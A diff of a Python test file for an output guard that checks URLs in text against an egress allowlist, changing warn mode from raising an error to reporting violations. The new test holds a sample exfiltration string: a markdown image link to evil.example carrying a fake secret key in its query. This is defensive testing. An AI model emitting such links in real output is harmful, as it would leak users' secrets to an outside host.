@@ -72,10 +72,12 @@ def test_prose_tail_trimmed_from_url_only():
         assert not v.check(text), text
 
 
-def test_empty_allowlist_blocks_every_url_and_warn_refused():
+def test_empty_allowlist_blocks_every_url_and_warn_only_reports():
     assert EgressAllowlistValidator([]).check("https://ok.com/")
-    with pytest.raises(ValueError):
-        EgressAllowlistValidator(["ok.com"], action=Action.WARN)
+    text = "![x](https://evil.example/?k=sk-abcdefghijklmnopqrstuvwxyz0123) https://evil.example/"
+    r = OutputGuard([EgressAllowlistValidator(["ok.com"], action=Action.WARN)]).process(text)
+    assert r.allowed and r.text == text
+    assert r.violations and all(v.action == Action.WARN for v in r.violations)
 
 
 def test_default_guard_switches_to_allowlist():
